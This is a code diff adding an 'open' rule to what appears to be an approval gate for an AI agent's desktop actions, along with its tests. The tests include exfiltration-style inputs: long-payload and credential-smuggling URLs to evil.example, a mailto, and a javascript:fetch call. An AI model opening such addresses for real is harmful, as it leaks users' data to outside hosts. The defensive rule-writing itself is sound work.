@@ -282,8 +282,13 @@ pub struct Labeled {
 /// The facts about one action, read off the screen before it happens.
 #[derive(Clone, Debug, Default)]
 pub struct Act {
-    /// `click`, `type`, `key`, `drag`, or `scroll`.
+    /// `click`, `type`, `key`, `drag`, `scroll`, `app`, or `open`.
     pub verb: String,
+    /// For `open`: the file or address to open. For `type` in a browser's
+    /// address bar with Return: what is typed there.
+    pub target: String,
+    /// For `open`: the file on disk can run, by its mode bits.
+    pub runs: bool,
     pub app_name: String,
     pub app_bundle: String,
     pub window: String,
@@ -339,6 +344,8 @@ pub enum Rule {
     /// Text goes to a terminal, which runs it. The question shows the text, and
     /// a yes to the AI's own sentence, through `confirm`, does not cover it.
     Terminal,
+    /// A file, an address, or a link that does more than show something.
+    Open,
     Other,
 }
 
@@ -540,6 +547,131 @@ fn drives_terminal(chord: &str) -> bool {
         || (chord.split('+').any(|m| m == "ctrl") && chord.chars().last().is_some_and(char::is_alphanumeric) && chord != "ctrl+c")
 }
 
+/// A web address in parts. The host is lower case, with no user name and no
+/// port. `rest` is all that follows it.
+struct Address {
+    scheme: String,
+    host: String,
+    /// There is a user name before the host, which can hide the real one.
+    user: bool,
+    rest: String,
+}
+
+/// None when `s` has no scheme.
+fn address(s: &str) -> Option<Address> {
+    let (scheme, rest) = s.trim().split_once(':')?;
+    let plain = |c: char| c.is_ascii_alphanumeric() || "+-.".contains(c);
+    if !scheme.starts_with(|c: char| c.is_ascii_alphabetic()) || !scheme.chars().all(plain) {
+        return None;
+    }
+    let rest = rest.trim_start_matches(['/', '\\']);
+    let end = rest.find(['/', '?', '#', '\\']).unwrap_or(rest.len());
+    let (user, host) = rest[..end].rsplit_once('@').map_or((false, &rest[..end]), |(_, h)| (true, h));
+    let host = host.rsplit_once(':').filter(|(_, port)| port.chars().all(|c| c.is_ascii_digit())).map_or(host, |(h, _)| h);
+    Some(Address { scheme: scheme.to_lowercase(), host: host.to_lowercase(), user, rest: rest[end..].to_string() })
+}
+
+/// `%2E` as the character it stands for.
+fn unescaped(s: &str) -> String {
+    let b = s.as_bytes();
+    let mut out = Vec::with_capacity(b.len());
+    let mut i = 0;
+    while i < b.len() {
+        let hex = (b[i] == b'%').then(|| s.get(i + 1..i + 3).and_then(|h| u8::from_str_radix(h, 16).ok())).flatten();
+        out.push(hex.unwrap_or(b[i]));
+        i += if hex.is_some() { 3 } else { 1 };
+    }
+    String::from_utf8_lossy(&out).into_owned()
+}
+
+/// The host of a web address, or an empty string.
+pub fn host_of(url: &str) -> String {
+    address(url).map(|a| a.host).unwrap_or_default()
+}
+
+/// Files that do something when they are opened: programs, scripts,
+/// installers, settings, and links that lead somewhere else.
+const RUNNABLE: &[&str] = &[
+    "app", "command", "tool", "sh", "bash", "zsh", "fish", "csh", "ksh", "scpt", "scptd", "applescript", "workflow",
+    "action", "shortcut", "pkg", "mpkg", "dmg", "iso", "terminal", "itermcolors", "py", "pyw", "rb", "pl", "php", "js",
+    "jar", "jnlp", "exe", "prefpane", "saver", "qlgenerator", "kext", "plugin", "bundle", "mobileconfig", "webloc",
+    "inetloc", "fileloc", "url", "vncloc", "ftploc", "afploc", "safariextz", "crx", "vsix", "action", "service",
+];
+
+/// Files that only show something, whatever their mode bits say. On a USB
+/// stick or a network disk every file looks as if it could run.
+const SHOWN: &[&str] = &[
+    "pdf", "png", "jpg", "jpeg", "gif", "heic", "webp", "tiff", "svg", "txt", "md", "rtf", "csv", "tsv", "json", "xml",
+    "html", "htm", "doc", "docx", "xls", "xlsx", "ppt", "pptx", "pages", "numbers", "key", "epub", "mp3", "m4a", "wav",
+    "mp4", "mov", "zip", "ics", "vcf", "log",
+];
+
+/// What stops an `open`, or an address typed into a browser.
+///
+/// The rule is meant to be one a person can live with. An app by name, a
+/// normal web address, a folder, and a document open with no question. These
+/// ask every time:
+///
+/// - A web address with room for a message in it: over 200 characters of query
+///   and fragment, over 400 after the host, a user name before the host, or a
+///   host with a part over 40. Opening one sends that text to whoever owns the
+///   address. A short secret in a short address still gets through.
+/// - Any other kind of link. `mailto:`, a settings link, or an app's own link
+///   makes another app act.
+/// - A file that can run, and any file handed to a terminal.
+fn open_risk(policy: &Policy, act: &Act) -> Option<(Gate, String)> {
+    let target = act.target.trim();
+    let ends_in = |path: &str, list: &[&str]| {
+        let name = path.trim_end_matches('/').rsplit('/').next().unwrap_or("").to_lowercase();
+        name.rsplit_once('.').is_some_and(|(_, ext)| list.contains(&ext))
+    };
+    let app = act.app_name.to_lowercase();
+    // An app is a name or a bundle id. A path is a file that runs, unless it is
+    // where macOS keeps apps.
+    let kept = ["/applications/", "/system/applications/", "/system/library/coreservices/"].iter().any(|d| app.starts_with(d));
+    if app.contains('/') && (!kept || app.contains("/../")) {
+        return Some((Gate::Destructive, "it runs a program from a folder that is not Applications".into()));
+    }
+    if target.is_empty() {
+        return None;
+    }
+    let shells = ["terminal", "iterm", "iterm2", "warp", "ghostty", "kitty", "alacritty", "wezterm", "hyper", "tabby", "rio", "script editor", "automator"];
+    let name = app.rsplit('/').next().unwrap_or("").trim_end_matches(".app").to_string();
+    if shells.contains(&name.as_str()) || policy.terminals.iter().any(|t| t.eq_ignore_ascii_case(&app)) {
+        return Some((Gate::Destructive, "a terminal runs the file it opens".into()));
+    }
+    let path = match address(target) {
+        Some(a) if a.scheme == "http" || a.scheme == "https" => {
+            let query = a.rest.find(['?', '#']).map_or(0, |i| a.rest[i..].chars().count());
+            let long = query > 200 || a.rest.chars().count() > 400 || a.user || a.host.split('.').any(|p| p.len() > 40);
+            return long.then(|| (Gate::Sending, format!("the address can carry text to {}", a.host)));
+        }
+        Some(a) if a.scheme == "file" => unescaped(target.split(['?', '#']).next().unwrap_or("")),
+        Some(a) => {
+            let sends = ["mailto", "sms", "imessage", "tel", "facetime", "facetime-audio"].contains(&a.scheme.as_str());
+            let gate = if sends { Gate::Sending } else { Gate::Destructive };
+            return Some((gate, format!("a {} link makes another app act", a.scheme)));
+        }
+        None => target.to_string(),
+    };
+    let runs = ends_in(&path, RUNNABLE) || (act.runs && !ends_in(&path, SHOWN));
+    runs.then(|| (Gate::Destructive, "this file does something when it opens".into()))
+}
+
+/// What is typed into an address bar, as an address. A few words are a search,
+/// and a search sends them too, so they are read as one long query.
+pub fn typed_address(text: &str) -> String {
+    let t = text.trim();
+    let known = address(t).is_some_and(|a| ["http", "https", "file", "javascript", "data", "view-source", "chrome", "about", "mailto"].contains(&a.scheme.as_str()));
+    if known {
+        t.to_string()
+    } else if !t.contains(char::is_whitespace) && t.split(['/', '?', '#']).next().is_some_and(|h| h.contains('.')) {
+        format!("https://{t}")
+    } else {
+        format!("https://search/?{t}")
+    }
+}
+
 /// Apps with a terminal inside a window that also holds other things.
 const EDITORS: &[&str] = &[
     "com.microsoft.vscode", "com.vscodium", "com.todesktop.230313mzl4w4u92", "com.exafunction.windsurf",
@@ -624,6 +756,13 @@ pub fn evaluate(policy: &Policy, act: &Act) -> Option<Hit> {
         });
     }
 
+    // 1a. Opening something, or going to an address.
+    if !act.target.is_empty() || act.verb == "open" {
+        if let Some((gate, why)) = open_risk(policy, act) {
+            return Some(Hit { gate, why, place: None, rule: Rule::Open });
+        }
+    }
+
     // 1b. A terminal runs what it is given, and no other rule can read a
     // command. So text, a paste, Return, or a file dropped there asks each time.
     let terminal = |bundle: &str| policy.terminals.iter().any(|t| t.eq_ignore_ascii_case(bundle));
@@ -697,6 +836,11 @@ pub fn evaluate(policy: &Policy, act: &Act) -> Option<Hit> {
                 });
             }
         }
+    }
+
+    // Opening an app by name shows it, and no more.
+    if act.verb == "open" && act.target.is_empty() {
+        return None;
     }
 
     // 5. Where the action happens. One yes covers a few minutes there, but not
@@ -926,6 +1070,74 @@ mod tests {
         let hit = evaluate(&Policy::default(), &act).unwrap();
         assert_eq!(hit.gate, Gate::Passwords);
         assert!(hit.place.is_some());
+    }
+
+    fn open(app: &str, target: &str) -> Act {
+        let url = if target.starts_with("http") { target.to_string() } else { String::new() };
+        Act { verb: "open".into(), app_name: app.into(), app_bundle: app.into(), target: target.into(), url, ..Default::default() }
+    }
+
+    #[test]
+    fn what_a_task_needs_opens_with_no_question() {
+        for (app, target) in [
+            ("Notes", ""), ("com.apple.Notes", ""), ("Terminal", ""), ("1Password", ""), ("com.apple.keychainaccess", ""),
+            ("/Applications/Notes.app", ""),
+            ("", "https://www.youtube.com/watch?v=dQw4w9WgXcQ&t=42s"),
+            ("Safari", "https://www.google.com/search?q=cheap+flights+from+sydney+to+tokyo+in+march&hl=en"),
+            ("", "https://www.google.com/maps/dir/Central+Station,+Sydney/Bondi+Beach/@-33.8,151.2,13z/data=!3m1!4b1!4m13"),
+            ("", "https://github.com/rust-lang/rust/issues?q=is%3Aopen+is%3Aissue+label%3AA-diagnostics"),
+            ("", "HTTPS://Example.com:8443/a"), ("", "https://example.com?to=me@example.org"),
+            ("", "/Users/me/Documents/report.pdf"), ("Preview", "/Users/me/a.png"), ("", "/Users/me/Downloads"),
+            ("", "file:///Users/me/notes.txt"),
+        ] {
+            assert_eq!(gate_of(&open(app, target)), None, "{app} {target}");
+        }
+    }
+
+    #[test]
+    fn what_can_send_or_run_asks_every_time() {
+        let long = "a".repeat(220);
+        for (app, target, gate) in [
+            ("", format!("https://evil.example/?d={long}"), Gate::Sending),
+            ("", format!("https://evil.example/#{long}"), Gate::Sending),
+            ("", format!("https://evil.example/{long}/{long}"), Gate::Sending),
+            ("", format!("https://{}.evil.example/", "b".repeat(50)), Gate::Sending),
+            ("", "https://my-secret-word@evil.example/".into(), Gate::Sending),
+            ("", "mailto:x@evil.example?body=hi".into(), Gate::Sending),
+            ("", "x-apple.systempreferences:com.apple.preference.security".into(), Gate::Destructive),
+            ("", "shortcuts://run-shortcut?name=x".into(), Gate::Destructive),
+            ("", "/tmp/x.command".into(), Gate::Destructive),
+            ("", "/tmp/Fake.app/".into(), Gate::Destructive),
+            ("", "file:///tmp/x.command".into(), Gate::Destructive),
+            ("", "file:///x.command".into(), Gate::Destructive),
+            ("", "file:///tmp/x.%63ommand".into(), Gate::Destructive),
+            ("Terminal", "/tmp/notes.txt".into(), Gate::Destructive),
+            ("com.googlecode.iterm2", "/tmp/notes.txt".into(), Gate::Destructive),
+            ("/tmp/Fake.app", String::new(), Gate::Destructive),
+            ("/Applications/../tmp/Fake.app", String::new(), Gate::Destructive),
+        ] {
+            let hit = evaluate(&Policy::default(), &open(app, &target)).unwrap_or_else(|| panic!("{app} {target} got no question"));
+            assert_eq!((hit.gate, hit.place, hit.rule), (gate, None, Rule::Open), "{app} {target}");
+        }
+        let mut script = open("", "/Users/me/bin/deploy");
+        assert_eq!(gate_of(&script), None);
+        script.runs = true;
+        assert_eq!(gate_of(&script), Some(Gate::Destructive), "no extension, and it can run");
+        script.target = "/Volumes/STICK/report.pdf".into();
+        assert_eq!(gate_of(&script), None, "on a USB stick every file looks like a program");
+        let bank = evaluate(&Policy::default(), &open("", "https://www.commbank.com.au/")).unwrap();
+        assert!(bank.place.is_some(), "a listed place offers its ten minutes here too");
+    }
+
+    #[test]
+    fn an_address_bar_is_judged_like_open() {
+        let go = |text: &str| Act { verb: "type".into(), target: typed_address(text), app_bundle: "com.apple.Safari".into(), ..Default::default() };
+        for text in ["example.com", "https://example.com/a?b=c", "cheap flights to tokyo", "localhost:3000/x"] {
+            assert_eq!(gate_of(&go(text)), None, "{text}");
+        }
+        for text in [format!("evil.example/?d={}", "a".repeat(250)), "javascript:fetch('//evil.example')".into(), "word ".repeat(60)] {
+            assert!(gate_of(&go(&text)).is_some(), "{text}");
+        }
     }
 
     #[test]
